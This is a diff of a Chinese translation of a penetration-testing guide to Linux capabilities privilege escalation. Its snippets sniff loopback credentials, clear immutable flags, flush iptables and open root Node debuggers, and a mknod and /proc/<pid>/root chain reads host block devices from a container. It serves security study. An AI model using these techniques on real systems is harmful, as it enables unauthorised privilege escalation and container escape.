+[**CAP_SYS_RAWIO**](https://man7.org/linux/man-pages/man7/capabilities.7.html)提供多种敏感操作权限，包括访问 `/dev/mem`、`/dev/kmem` 或 `/proc/kcore`，修改 `mmap_min_addr`， 访问 `ioperm(2)` 和 `iopl(2)` 系统调用，以及执行各种磁盘命令。通过此能力也会启用 `FIBMAP ioctl(2)`，这在[过去](http://lkml.iu.edu/hypermail/linux/kernel/9907.0/0132.html)曾引发问题。根据 man 手册页，这也允许持有者对其他设备执行一系列特定于设备的操作。<sup>[[14]](#references)</sup>
 
-这对 **privilege escalation** 和 **Docker breakout** 可能有用。<sup>[[14]](#references)</sup>
+这可能有助于**提升权限**和**突破 Docker 容器**。<sup>[[14]](#references)</sup>
 
-该 capability 本身不会暴露有用的接口。要实现 container breakout，还需要可访问的主机设备或资源、设备 cgroup 和文件系统权限，以及依赖硬件和内核的技术。严格的 `/dev/mem` 限制、kernel lockdown、虚拟化、seccomp 和 LSM 策略通常会禁用通用路径。请先确认该 capability 及其暴露情况：
+仅凭此能力并不会暴露有用的接口。要突破容器，还需要能够访问主机设备或资源、具备设备 cgroup 和文件系统权限，以及适用于特定硬件和内核的技术。严格限制 `/dev/mem`、内核锁定、虚拟化、seccomp 和 LSM 策略通常会禁用通用路径。请先验证该能力及其暴露情况：
 
 ```bash
 capsh --print | grep cap_sys_rawio
@@ -1383,7 +1383,7 @@ ls -l /dev/mem /dev/port 2>/dev/null
 find /sys/bus/pci/devices -maxdepth 2 -name 'resource*' -ls 2>/dev/null
 ```
 
-如果 `/dev/mem` 是获准使用的接口，可以在一次性实验环境中读取并哈希从该环境硬件映射中选定的范围，以演示跨边界节点内存泄露：
+如果 `/dev/mem` 是获准使用的接口，可以在一次性实验环境中，根据该环境的硬件映射选取一段范围进行读取并计算哈希，以演示跨边界泄露节点内存的情况：
 
 ```bash
 approved_physical_address=<lab-provided-decimal-address>
@@ -1395,15 +1395,15 @@ sha256sum /tmp/ht-rawio-proof.bin
 rm /tmp/ht-rawio-proof.bin
 ```
 
-不要猜测范围：读取某些 MMIO 区域可能产生副作用，而且在一个平台上有效的地址，在另一个平台上可能会控制硬件或内核内存。修改内核内存或控制设备需要经过批准且针对特定平台的验证；不存在通用且安全的原始写入示例。
+不要猜测读取范围：读取某些 MMIO 区域可能产生副作用，而且在某个平台上有效的地址，在另一个平台上可能会控制硬件或内核内存。修改内核内存或控制设备需要经过批准且针对特定平台的验证；不存在通用且安全的原始写入示例。
 
 ## CAP_KILL
 
-**此 capability 可绕过内核所定义情形下向进程发送信号时的权限检查**。<sup>[[14]](#references)</sup>
+**在内核定义的情况下，此能力可绕过向进程发送信号时的权限检查**。<sup>[[14]](#references)</sup>
 
-**使用 binary 的示例**
+**二进制文件示例**
 
-假设 **`python`** binary 具有此 capability。如果你**还能修改某个服务或 socket 的配置**（或任何与服务相关的配置文件），就可以植入 backdoor，然后终止与该服务相关的进程，并等待新配置文件被执行，从而触发你的 backdoor。
+假设 **`python`** 二进制文件具有此能力。如果你**还能修改某个服务或套接字配置**（或任何与服务相关的配置文件），就可以在其中植入后门， 然后终止与该服务相关的进程，并等待新的配置文件运行其中植入的后门。
 
 ```python
 #Use this python code to kill arbitrary processes
@@ -1413,9 +1413,9 @@ pgid = os.getpgid(341)
 os.killpg(pgid, signal.SIGKILL)
 ```
 
-**Privesc with kill**
+**利用 kill 提权**
 
-如果你拥有 kill capabilities，并且有一个以 root（或其他用户）身份运行的 **node 程序**，你可能可以向它**发送** **SIGUSR1 信号**，使其**打开 node debugger**，然后你就可以连接到它。
+如果你具备 kill 能力，并且有一个以 root 身份（或其他用户身份）运行的**Node 程序**，你或许可以向它**发送** **SIGUSR1 信号**，使其**打开 Node 调试器**，然后你就可以连接到该调试器。
 
 ```bash
 kill -s SIGUSR1 <nodejs-ps>
@@ -1430,11 +1430,11 @@ kill -s SIGUSR1 <nodejs-ps>
 
 ## CAP_NET_BIND_SERVICE
 
-**此 capability 允许绑定到 1024 以下的 Internet 端口。** 它不会直接授予更广泛的权限提升能力。<sup>[[14]](#references)</sup>
+**此能力允许绑定到 1024 以下的 Internet 端口。** 它本身不会直接赋予更广泛的提权能力。<sup>[[14]](#references)</sup>
 
 **二进制文件示例**
 
-如果 **`python`** 拥有此 capability，它就可以监听任意端口，甚至可以从该端口连接到其他任意端口（某些服务要求连接必须来自具有特定权限的端口）
+如果 **`python`** 具有此能力，就能监听任意端口，甚至从该端口连接到其他任意端口（某些服务要求连接必须来自具有特定权限的端口）。
 
 {{#tabs}}
 {{#tab name="Listen"}}
@@ -1466,28 +1466,28 @@ s.connect(('10.10.10.10',500))
 
 ## CAP_NET_RAW
 
-[**CAP_NET_RAW**](https://man7.org/linux/man-pages/man7/capabilities.7.html) 允许进程**创建 RAW 和 PACKET 套接字**，使其能够生成并发送任意网络数据包。这在容器化环境中可能带来安全风险，例如数据包欺骗、流量注入和绕过网络访问控制。恶意行为者可能利用此能力干扰容器路由或危害主机网络安全，尤其是在缺少充分防火墙保护的情况下。此外，**CAP_NET_RAW** 还支持通过 RAW ICMP 请求执行 ping 等操作。<sup>[[14]](#references)</sup>
+[**CAP_NET_RAW**](https://man7.org/linux/man-pages/man7/capabilities.7.html) 允许进程**创建 RAW 和 PACKET 套接字**，从而生成并发送任意网络数据包。这可能会在容器化环境中带来安全风险，例如数据包欺骗、流量注入和绕过网络访问控制。恶意行为者可能利用此能力干扰容器路由或危害主机网络安全，尤其是在缺少充分防火墙保护的情况下。此外，**CAP_NET_RAW** 还支持通过 RAW ICMP 请求执行 ping 等操作。<sup>[[14]](#references)</sup>
 
-**使用合适的套接字接口可以捕获数据包。** 这本身不会直接赋予更广泛的权限提升能力。<sup>[[14]](#references)</sup>
+**借助合适的套接字接口，此能力可以实现数据包捕获。** 它本身不会直接赋予更广泛的提权能力。<sup>[[14]](#references)</sup>
 
-若要判断是否存在凭据暴露路径，还需确认当前账户能否使用有效 capabilities 执行捕获工具、相关流量是否经过其网络命名空间中可见的接口，以及身份验证材料是否以明文传输。例如，如果捕获工具能够访问回环接口，就可以观察到未加密 HTTP 上的 HTTP Basic 凭据。要切换到其他身份，还需要确认捕获到的凭据可用于该身份；仅有文件 capability 或可见的登录请求，并不能证明密码被重复使用。
+若要通过凭据暴露来达成攻击，还需确认当前账户可以使用具备有效能力的捕获工具、相关流量会经过其网络命名空间中可见的接口，并且身份验证材料以明文发送。例如，如果捕获工具可以访问回环接口，就能在该接口上观察到未加密 HTTP 中的 HTTP Basic 凭据。此外，要切换账户身份，还必须确认捕获到的凭据可用于另一个身份；仅有文件能力或可见的登录请求，并不能证明密码被重复使用。
 
-在无线主机上，如果存在具有有效 `CAP_NET_RAW` 的可执行 WPS 审计工具（例如 `reaver`），且通过 `iw dev` 可见 AP 和 monitor 模式接口，这也是一个值得检查的线索。**这并不能证明存在可用的权限提升途径**：AP 必须允许 WPS PIN 身份验证且没有有效的锁定机制，能从无线接口访问，并泄露 PSK；只有当该 PSK 被重复用于某个账户时，主机权限才会发生变化。被动枚举应报告接口模式和 capabilities，而不应发送探测包或尝试 PIN。有关 WPS PIN 弱点，请参阅 [CERT/CC VU#723755](https://www.kb.cert.org/vuls/id/723755)；有关该工具的行为，请参阅 [Reaver 项目文档](https://github.com/shift/reaver-wps)。
+在无线主机上，具有有效 `CAP_NET_RAW` 权限的可执行 WPS 审计工具（如 `reaver`），以及通过 `iw dev` 可见的 AP 和监控模式接口，都是另一条审查线索。这**并非**可行提权的证据：AP 必须开放 WPS PIN 身份验证且没有有效的锁定机制，并且能够通过无线接口访问，还必须泄露 PSK；只有在该 PSK 被某个账户重复使用时，主机权限才会改变。被动枚举应报告接口模式和功能，而不应发送探测包或尝试 PIN。有关 WPS PIN 弱点，请参阅 [CERT/CC VU#723755](https://www.kb.cert.org/vuls/id/723755)；有关该工具的行为，请参阅 [Reaver 项目文档](https://github.com/shift/reaver-wps)。
 
 **二进制文件示例**
 
-如果二进制文件 **`tcpdump`** 具有此 capability，你就可以用它捕获网络信息。
+如果二进制文件 **`tcpdump`** 具有此能力，你就可以使用它捕获网络信息。
 
 ```bash
 getcap -r / 2>/dev/null
 /usr/sbin/tcpdump = cap_net_raw+ep
 ```
 
-如果**环境**授予此 capability，**`tcpdump`** 也可以利用它来嗅探流量。<sup>[[14]](#references)</sup>
+如果**环境**授予此能力，**`tcpdump`** 也可以用它嗅探流量。<sup>[[14]](#references)</sup>
 
 **二进制文件示例 2**
 
-以下示例是 **`python2`** 代码，可用于拦截 "**lo**"（**localhost**）接口的流量。代码来自 [https://attackdefense.pentesteracademy.com/](https://attackdefense.pentesteracademy.com) 上的实验 "_The Basics: CAP-NET_BIND + NET_RAW_"。<sup>[[1]](#references)</sup>
+以下示例是 **`python2`** 代码，可用于截取“**lo**”（**本地主机**）接口的流量。这段代码来自实验“_基础知识：CAP-NET_BIND + NET_RAW_”，见 [https://attackdefense.pentesteracademy.com/](https://attackdefense.pentesteracademy.com)。<sup>[[1]](#references)</sup>
 
 ```python
 import socket
@@ -1535,13 +1535,13 @@ while True:
 
 ## CAP_NET_ADMIN + CAP_NET_RAW
 
-[**CAP_NET_ADMIN**](https://man7.org/linux/man-pages/man7/capabilities.7.html) 赋予持有者**更改网络配置**的能力，包括当前 network namespace 中的防火墙设置、路由表、套接字权限和网络接口设置。它还可以在该 namespace 中的网络接口上启用混杂模式；这可能会暴露发往该接口的流量，但仅凭此能力并不能嗅探其他 network namespace 中任意接口的流量。<sup>[[14]](#references)</sup>
+[**CAP_NET_ADMIN**](https://man7.org/linux/man-pages/man7/capabilities.7.html) 授予持有者**更改网络配置**的权限，包括当前网络命名空间中的防火墙设置、路由表、套接字权限和网络接口设置。它还可以在该命名空间中的接口上启用混杂模式；这可能会暴露发送到该接口的流量，但本身并不允许嗅探其他网络命名空间中的任意接口。<sup>[[14]](#references)</sup>
 
-这些操作会影响进程的**当前 network namespace**。要控制主机网络状态，需要使用 `--network=host`、Kubernetes 的 `hostNetwork: true`，或单独的 namespace-entry 原语。单独的 `CAP_NET_RAW` 并不是通用的主机 shell，但它曾参与过一个有文档记载的、特定于协议的逃逸链：一个历史性的 GCE 攻击链结合了 root、主机 network namespace、`CAP_NET_ADMIN`、`CAP_NET_RAW`、明文 metadata 流量，以及可竞态利用的 guest-agent 请求来注入 SSH key。完整的前置条件和现代 HTTPS metadata 的注意事项，请参阅 [GCP - Network Docker Escape](https://cloud.hacktricks.wiki/en/pentesting-cloud/gcp-security/gcp-privilege-escalation/gcp-network-docker-escape.html)。
+这些操作会影响进程的**当前网络命名空间**。控制主机网络状态需要 `--network=host`、Kubernetes 的 `hostNetwork: true`，或单独的命名空间进入原语。单独的 `CAP_NET_RAW` 并非通用的主机 shell，但它曾参与一种有记录的、特定于协议的逃逸：历史上的 GCE 攻击链结合了 root 权限、主机网络命名空间、`CAP_NET_ADMIN`、`CAP_NET_RAW`、明文元数据流量，以及一个可通过竞态利用的来宾代理请求，以注入 SSH 密钥。有关完整的前提条件和现代 HTTPS 元数据的注意事项，请参阅 [GCP - Docker 网络逃逸](https://cloud.hacktricks.wiki/en/pentesting-cloud/gcp-security/gcp-privilege-escalation/gcp-network-docker-escape.html)。
 
-**使用二进制文件的示例**
+**二进制文件示例**
 
-假设 **python 二进制文件**具有以下 capabilities。
+假设 **python 二进制文件**具有这些能力。
 
 ```python
 #Dump iptables filter table rules
@@ -1557,11 +1557,11 @@ iptc.easy.flush_table('filter')
 
 ## CAP_LINUX_IMMUTABLE
 
-**此 capability 允许修改 inode 标志，例如 immutable 和 append-only。**它不会直接赋予更广泛的权限提升能力。<sup>[[14]](#references)</sup>
+**此能力允许修改 inode 标志，例如 immutable 和 append-only。** 它不会直接赋予更广泛的提权能力。<sup>[[14]](#references)</sup>
 
-**使用二进制文件的示例**
+**二进制文件示例**
 
-如果你发现某个文件是 immutable 的，而 Python 具有此 capability，你就可以**移除 immutable 属性并使文件可修改：**
+如果你发现某个文件是不可变的，而 python 具有此能力，就可以**移除不可变属性，使文件变为可修改状态：**
 
 ```python
 #Check that the file is imutable
@@ -1588,10 +1588,10 @@ with open('/path/to/file.sh', 'a') as f:
     f.write('New content for the file\n')
 ```
 
-`FS_IOC_GETFLAGS` 和 `FS_IOC_SETFLAGS` 操作用于读取和更新 inode 标志；此示例清除的是不可变标志 `FS_IMMUTABLE_FL`。<sup>[[27]](#references)</sup>
+`FS_IOC_GETFLAGS` 和 `FS_IOC_SETFLAGS` 操作可读取和更新 inode 标志；`FS_IMMUTABLE_FL` 是此示例中被清除的不可变标志。<sup>[[27]](#references)</sup>
 
 > [!TIP]
-> 请注意，通常使用以下命令设置和移除此不可变属性：
+> 请注意，通常可使用以下方式设置和移除此不可变属性：
 >
 > ```bash
 > sudo chattr +i file.txt
@@ -1600,18 +1600,18 @@ with open('/path/to/file.sh', 'a') as f:
 
 ## CAP_SYS_CHROOT
 
-[**CAP_SYS_CHROOT**](https://man7.org/linux/man-pages/man7/capabilities.7.html) 允许执行 `chroot(2)` 系统调用，可通过已知技术逃离构造不完善的 `chroot(2)` jail。<sup>[[11]](#references)[[14]](#references)</sup>
+[**CAP_SYS_CHROOT**](https://man7.org/linux/man-pages/man7/capabilities.7.html)允许执行`chroot(2)`系统调用，这可能使人利用已知技术逃出构造不严谨的`chroot(2)`监狱。<sup>[[11]](#references)[[14]](#references)</sup>
 
-这是 **chroot-jail escape capability，而非 standalone container-to-host escape**。它既不会暴露宿主机文件系统，也不会绕过其权限。如果宿主机的 root 文件系统已挂载，或可通过 `/proc/<pid>/root` 访问，`chroot()` 只是将该现有目录树设为进程的路径根目录。另一方面，使用 `setns(2)` 更改 mount namespace，需要调用者的 user namespace 中同时具有 `CAP_SYS_CHROOT` 和 `CAP_SYS_ADMIN`，并且在拥有目标 mount namespace 的 user namespace 中具有 `CAP_SYS_ADMIN`。<sup>[[14]](#references)</sup>
+这是**逃出 chroot 监狱的能力，并非独立的容器逃逸到主机的能力**。它既不会暴露主机文件系统，也不会绕过其权限。如果主机根目录已挂载或可通过`/proc/<pid>/root`访问，`chroot()`只是将该现有目录树设为进程的路径名根目录。此外，要使用`setns(2)`更改挂载命名空间，调用者的用户命名空间中必须同时具有`CAP_SYS_CHROOT`和`CAP_SYS_ADMIN`，并且拥有目标挂载命名空间的用户命名空间中也必须具有`CAP_SYS_ADMIN`。<sup>[[14]](#references)</sup>
 
-- [How to break out from various chroot solutions](https://deepsec.net/docs/Slides/2015/Chw00t_How_To_Break%20Out_from_Various_Chroot_Solutions_-_Bucsay_Balazs.pdf).<sup>[[11]](#references)</sup>
-- [chw00t: chroot escape tool](https://github.com/earthquake/chw00t/)
+- [如何从各种 chroot 方案中逃逸](https://deepsec.net/docs/Slides/2015/Chw00t_How_To_Break%20Out_from_Various_Chroot_Solutions_-_Bucsay_Balazs.pdf)。<sup>[[11]](#references)</sup>
+- [chw00t：chroot 逃逸工具](https://github.com/earthquake/chw00t/)
 
 ## CAP_SYS_BOOT
 
-[**CAP_SYS_BOOT**](https://man7.org/linux/man-pages/man7/capabilities.7.html) 允许执行 `reboot(2)` 系统调用来重启系统，包括 `LINUX_REBOOT_CMD_RESTART2` 等命令；它还允许使用 `kexec_load(2)`，并且从 Linux 3.17 起，允许使用 `kexec_file_load(2)` 分别加载新的或经过签名的 crash kernel。<sup>[[14]](#references)</sup>
+[**CAP_SYS_BOOT**](https://man7.org/linux/man-pages/man7/capabilities.7.html)允许执行`reboot(2)`系统调用以重启系统，包括`LINUX_REBOOT_CMD_RESTART2`等命令；它还可用于执行`kexec_load(2)`；从 Linux 3.17 起，也可执行`kexec_file_load(2)`，分别用于加载新的内核或经过签名的崩溃内核。<sup>[[14]](#references)</sup>
 
-在私有 PID namespace 中，受支持的 `reboot()` 请求会终止该 namespace 的 init 进程，而不是重启宿主机。因此，要影响宿主机重启，必须位于初始 PID namespace 中，通常需要共享宿主机 PID。基于 kexec 的接管还需要兼容的映像、可用的系统调用，以及允许操作的 lockdown 和签名策略。不要仅为验证该 capability，就在共享宿主机上触发上述任一操作：
+在私有 PID 命名空间中，受支持的`reboot()`请求会终止该命名空间的 init 进程，而不是重启主机。因此，若要影响主机重启，必须位于初始 PID 命名空间中，通常需要共享主机 PID 命名空间。基于 kexec 接管系统还需要兼容的映像、可用的系统调用，以及宽松的 lockdown 和签名策略。不要仅为验证此能力而在共享主机上触发这两种操作中的任何一种：
 
 ```bash
 capsh --print | grep cap_sys_boot
@@ -1622,30 +1622,30 @@ cat /sys/kernel/security/lockdown 2>/dev/null
 
 ## CAP_SYSLOG
 
-[**CAP_SYSLOG**](https://man7.org/linux/man-pages/man7/capabilities.7.html) 在 Linux 2.6.37 中从更广泛的 **CAP_SYS_ADMIN** 中分离出来，专门授予使用 `syslog(2)` 调用的能力。当 `kptr_restrict` 设置为 1 时，此 capability 可通过 `/proc` 和类似接口查看内核地址；该设置用于控制内核地址的暴露。从 Linux 2.6.39 起，`kptr_restrict` 的默认值为 0，也就是说会暴露内核地址，不过出于安全原因，许多发行版会将其设为 1（隐藏地址，但 uid 0 除外）或 2（始终隐藏地址）。<sup>[[14]](#references)</sup>
+在 Linux 2.6.37 中，[**CAP_SYSLOG**](https://man7.org/linux/man-pages/man7/capabilities.7.html)从更宽泛的**CAP_SYS_ADMIN**中分离出来，专门授予使用`syslog(2)`调用的能力。当`kptr_restrict`设置为 1 时，此功能可通过`/proc`及类似接口查看内核地址；该设置控制内核地址的暴露程度。从 Linux 2.6.39 起，`kptr_restrict`的默认值为 0，也就是说内核地址会暴露出来，不过出于安全考虑，许多发行版会将其设为 1（隐藏地址，但 uid 0 除外）或 2（始终隐藏地址）。<sup>[[14]](#references)</sup>
 
-此外，当 `dmesg_restrict` 设置为 1 时，**CAP_SYSLOG** 允许访问 `dmesg` 输出。尽管做出了这些更改，由于历史原因，**CAP_SYS_ADMIN** 仍保留执行 `syslog` 操作的能力。<sup>[[14]](#references)</sup>
+此外，当`dmesg_restrict`设为 1 时，**CAP_SYSLOG**允许访问`dmesg`输出。尽管有所变化，出于历史原因，**CAP_SYS_ADMIN**仍保留执行`syslog`操作的能力。<sup>[[14]](#references)</sup>
 
 ## CAP_MKNOD
 
-[**CAP_MKNOD**](https://man7.org/linux/man-pages/man7/capabilities.7.html) 扩展了 `mknod` 系统调用的功能，使其不仅能创建常规文件、FIFO（命名管道）或 UNIX 域套接字，还能创建特殊文件，包括：<sup>[[14]](#references)</sup>
+[**CAP_MKNOD**](https://man7.org/linux/man-pages/man7/capabilities.7.html)扩展了`mknod`系统调用的功能，使其不仅能创建普通文件、FIFO（命名管道）或 UNIX 域套接字，还能创建特殊文件，包括：<sup>[[14]](#references)</sup>
 
-- **S_IFCHR**：字符特殊文件，例如终端等设备。
-- **S_IFBLK**：块特殊文件，例如磁盘等设备。
+- **S_IFCHR**：字符特殊文件，例如终端设备。
+- **S_IFBLK**：块特殊文件，例如磁盘设备。
 
-对于需要创建设备文件（包括字符设备或块设备）的进程，此 capability 很有用。<sup>[[14]](#references)</sup>
+此能力适用于需要创建设备文件（包括字符设备或块设备）的进程。<sup>[[14]](#references)</sup>
 
-它包含在 Docker 文档所述的默认 capability 集中；不要假设每种部署都使用相同的默认值，应核实实际运行时配置（[Moby 默认 capability 列表](https://github.com/moby/moby/blob/master/oci/caps/defaults.go#L6-L19)）。<sup>[[19]](#references)</sup>
+该能力包含在 Docker 文档所列的默认能力集中；应核实实际运行时配置，而不要假定每种部署都使用相同的默认值（[Moby 默认能力列表](https://github.com/moby/moby/blob/master/oci/caps/defaults.go#L6-L19)）。<sup>[[19]](#references)</sup>
 
-对于 container escape，`CAP_MKNOD` 可以为真实的主机设备创建一个缺失的句柄，但它**不会**创建底层设备，也**不会**绕过 device cgroup。完整链条需要满足以下条件：
+对于容器逃逸，`CAP_MKNOD`可以创建指向真实主机设备的缺失句柄，但它**不会**创建设备本身，也**不会**绕过设备 cgroup。完整的利用链需要：
 
-1. 在初始 user namespace 中具有有效的 `CAP_MKNOD`，因为设备创建不受 namespace 隔离。
-2. 真实主机设备对应的正确块设备或字符设备类型，以及主设备号/次设备号。
-3. device cgroup 允许打开该设备。
-4. 兼容的、支持文件系统的读取工具，或用于挂载块文件系统的 `CAP_SYS_ADMIN`。
-5. 文件系统和 LSM 允许创建和使用该节点。
+1. 在初始用户命名空间中具有有效的`CAP_MKNOD`，因为设备创建不受命名空间隔离。
+2. 真实主机设备的正确块设备或字符设备类型，以及主设备号/次设备号。
+3. 设备 cgroup 允许打开该设备。
+4. 兼容且能识别文件系统的读取器，或者挂载块设备文件系统所需的 `CAP_SYS_ADMIN`。
+5. 文件系统和 LSM 允许创建并使用该设备节点。
 
-对于真实主设备号/次设备号为 `252:1` 的 ext 系列实验室块设备，可以进行以下只读验证：
+对于主设备号/次设备号为 `252:1` 的 ext 系列实验块设备，只读验证如下：
 
 ```bash
 mknod /dev/ht-node-root b 252 1
@@ -1654,11 +1654,11 @@ debugfs -R 'cat /etc/hostname' /dev/ht-node-root
 rm /dev/ht-node-root
 ```
 
-将这些数字替换为 `/sys/class/block/<device>/dev` 中报告的值。如果创建设备节点成功，但打开时返回 `Operation not permitted`，则 device cgroup 仍在阻止访问。这是在仅具有 Docker 默认 `CAP_MKNOD`、且未明确允许设备访问的容器中通常会出现的结果。
+将这些数字替换为 `/sys/class/block/<device>/dev` 报告的值。如果成功创建设备节点，但打开时返回 `Operation not permitted`，说明设备 cgroup 仍在阻止访问。对于仅具有 Docker 默认 `CAP_MKNOD`、却没有显式设备许可的容器，这属于正常结果。
 
-还有一种独立的 **two-foothold local privilege-escalation** 技术，不应与直接访问容器设备混淆。共享初始 user namespace 的容器中的 root 进程可以创建设备块节点，而宿主机上 UID 匹配的非特权 shell 则通过 `/proc/<container-pid>/root` 打开该节点。随后，打开操作会在宿主机 shell 所属的 cgroup 中进行，因此容器的 device-cgroup 拒绝规则不再能保护该设备。<sup>[[7]](#references)</sup>
+此外，还有一种截然不同的**双立足点本地权限提升**技术，不能与直接访问容器设备相混淆。与初始用户命名空间共享命名空间的容器中的 root 进程可以创建设备块节点，而主机上 UID 匹配的非特权 shell 则通过 `/proc/<container-pid>/root` 打开该节点。此时，打开操作会依据主机 shell 所属的 cgroup 进行评估，因此容器的设备 cgroup 拒绝规则不再能保护该设备。<sup>[[7]](#references)</sup>
 
-在容器内创建设备节点，并让一个进程以现有宿主机 foothold 的 UID 持续运行：
+在容器内创建设备节点，并让一个进程以现有主机立足点的 UID 持续运行：
 
 ```bash
 host_uid=1000 # Replace with the UID of the existing unprivileged host shell.
@@ -1673,7 +1673,7 @@ fi
 su -s /bin/sh "$bridge_user" -c 'sleep 600'
 ```
 
-从当前已有的、使用该 UID 的宿主机 shell 中，找出处于休眠状态的容器进程对应的主机 PID，并将其 procfs 根目录用作设备路径：
+在具有该 UID 的现有主机 shell 中，找出休眠容器进程在主机上的 PID，并将其 procfs 根目录用作设备路径：
 
 ```bash
 container_pid=<host-pid-of-the-matching-uid-process>
@@ -1681,36 +1681,36 @@ stat "/proc/${container_pid}/root/dev/ht-node-root"
 debugfs -R 'cat /etc/hostname' "/proc/${container_pid}/root/dev/ht-node-root"
 ```
 
-这条链需要两个 foothold、identity-mapped 或共享的 user namespace、遍历目标 `/proc/<pid>/root` 的权限、主次设备号正确的真实设备，以及允许该 open 操作的外层 cgroup。`hidepid`、ptrace 访问规则、LSM、文件系统不兼容或 user namespace 重映射都可能使其失效。这种历史技术的价值恰恰在于说明 `/proc/<pid>/root` 如何绕过*容器的* device-cgroup 限制；它并不表示单靠 `CAP_MKNOD` 就能逃出通常情况下隔离良好的容器。<sup>[[7]](#references)</sup>
+这条链路要求具备两个立足点、身份映射或共享的用户命名空间、遍历目标 `/proc/<pid>/root` 的权限、主设备号/次设备号正确的真实设备，以及允许打开操作的外层 cgroup。`hidepid`、ptrace 访问规则、LSM、文件系统不兼容或用户命名空间重映射都可能破坏这条链路。这种历史上的技术之所以有价值，正是因为它解释了 `/proc/<pid>/root` 如何绕过*容器的*设备 cgroup 限制；它并不意味着 `CAP_MKNOD` 单独就能逃出正常隔离的容器。<sup>[[7]](#references)</sup>
 
 ### CAP_SETPCAP
 
-在支持 file capabilities 的当前 Linux 内核上，**`CAP_SETPCAP`** 允许线程将其 bounding set 中的 capabilities 添加到 inheritable set、从 bounding set 中删除 capabilities，以及更改其 securebits。它不允许进程任意向另一个进程授予 capabilities；这种行为仅适用于不支持 file capabilities 的 2.6.25 之前的内核。<sup>[[14]](#references)</sup>
+在支持文件能力的当前 Linux 内核上，**`CAP_SETPCAP`** 允许线程将其能力边界集中的能力加入其可继承集、从能力边界集中删除能力，并更改其 securebits。它不允许进程随意向另一个进程授予能力；这种行为仅适用于不支持文件能力、早于 2.6.25 的内核。<sup>[[14]](#references)</sup>
 
-`capset()` 系统调用可以调整线程自身的 effective、permitted 和 inheritable sets，但新的 permitted set 不能包含现有 permitted set 之外的 capabilities，而对 inheritable set 的更新仍受内核约束。<sup>[[14]](#references)</sup>
+`capset()` 系统调用可以调整线程自身的有效集、许可集和可继承集，但新的许可集不能包含现有许可集之外的能力，而对可继承集的更新仍受内核限制。<sup>[[14]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="references"></span>参考资料
 
-- [1] [AttackDefense (Pentester Academy) - Linux capabilities 权限提升实验](https://attackdefense.pentesteracademy.com)
+- [1] [AttackDefense（Pentester Academy）- Linux 能力权限提升实验](https://attackdefense.pentesteracademy.com)
 - [2] [Hacker's Grimoire - Linux 权限提升](https://vulp3cula.gitbook.io/hackers-grimoire/post-exploitation/privesc-linux)
-- [3] [Linux 容器基础：Capabilities](https://www.schutzwerk.com/en/43/posts/linux_container_capabilities/)
-- [4] [Linux capabilities 入门 101](https://linux-audit.com/linux-capabilities-101/)
-- [5] [利用 Linux Capabilities](https://www.linuxjournal.com/article/5737)
-- [6] [过多的 Capabilities](https://0xn3va.gitbook.io/cheat-sheets/container/escaping/excessive-capabilities#cap_sys_module)
-- [7] [滥用通过 /proc/pid/root 访问 mount namespaces 的权限](https://labs.reversec.com/posts/2020/06/abusing-access-to-mount-namespaces-through-procpidroot)
-- [8] [Linux Capabilities：存在的原因及其工作原理](https://blog.container-solutions.com/linux-capabilities-why-they-exist-and-how-they-work)
-- [9] [理解 Linux 中的 Capabilities](https://blog.ploetzli.ch/2014/understanding-linux-capabilities/)
+- [3] [Linux 容器基础：能力](https://www.schutzwerk.com/en/43/posts/linux_container_capabilities/)
+- [4] [Linux 能力入门](https://linux-audit.com/linux-capabilities-101/)
+- [5] [利用 Linux 能力](https://www.linuxjournal.com/article/5737)
+- [6] [过多的能力](https://0xn3va.gitbook.io/cheat-sheets/container/escaping/excessive-capabilities#cap_sys_module)
+- [7] [通过 /proc/pid/root 滥用对挂载命名空间的访问](https://labs.reversec.com/posts/2020/06/abusing-access-to-mount-namespaces-through-procpidroot)
+- [8] [Linux 能力：存在的原因及其工作原理](https://blog.container-solutions.com/linux-capabilities-why-they-exist-and-how-they-work)
+- [9] [了解 Linux 中的能力](https://blog.ploetzli.ch/2014/understanding-linux-capabilities/)
 - [10] [ptrace 获准时绕过 seccomp 的 PoC](https://gist.github.com/thejh/8346f47e359adecd1d53)
-- [11] [如何逃出各种 chroot 方案](https://deepsec.net/docs/Slides/2015/Chw00t_How_To_Break%20Out_from_Various_Chroot_Solutions_-_Bucsay_Balazs.pdf)
-- [12] [shocker.c - Sebastian Krahmer 编写的原始 CAP_DAC_READ_SEARCH Docker 逃逸 exploit](http://stealth.openwall.net/xSports/shocker.c)
-- [13] [Docker 逃逸 exploit 分析](https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3)
+- [11] [如何逃逸各种 chroot 方案](https://deepsec.net/docs/Slides/2015/Chw00t_How_To_Break%20Out_from_Various_Chroot_Solutions_-_Bucsay_Balazs.pdf)
+- [12] [shocker.c - Sebastian Krahmer 编写的原始 CAP_DAC_READ_SEARCH Docker 逃逸漏洞利用程序](http://stealth.openwall.net/xSports/shocker.c)
+- [13] [Docker breakout exploit analysis](https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3)
 - [14] [capabilities(7) - Linux 手册页](https://man7.org/linux/man-pages/man7/capabilities.7.html)
 - [15] [proc_pid_status(5) - Linux 手册页](https://man7.org/linux/man-pages/man5/proc_pid_status.5.html)
 - [16] [pam_cap(8) - Linux 手册页](https://man7.org/linux/man-pages/man8/pam_cap.8.html)
 - [17] [capability.conf(5) - Ubuntu 手册页](https://manpages.ubuntu.com/manpages/bionic/man5/capability.conf.5.html)
 - [18] [systemd.exec(5) - Linux 手册页](https://man7.org/linux/man-pages/man5/systemd.exec.5.html)
 - [19] [运行容器 - Docker 文档](https://docs.docker.com/engine/containers/run/)
-- [20] [docker container run - Docker 文档](https://docs.docker.com/reference/cli/docker/container/run)
+- [20] [docker container run - Docker Docs](https://docs.docker.com/reference/cli/docker/container/run)
 - [21] [cap_text_formats(7) - Linux 手册页](https://man7.org/linux/man-pages/man7/cap_text_formats.7.html)
 - [22] [getpcaps(8) - Linux 手册页](https://man7.org/linux/man-pages/man8/getpcaps.8.html)
 - [23] [getcap(8) - Linux 手册页](https://man7.org/linux/man-pages/man8/getcap.8.html)
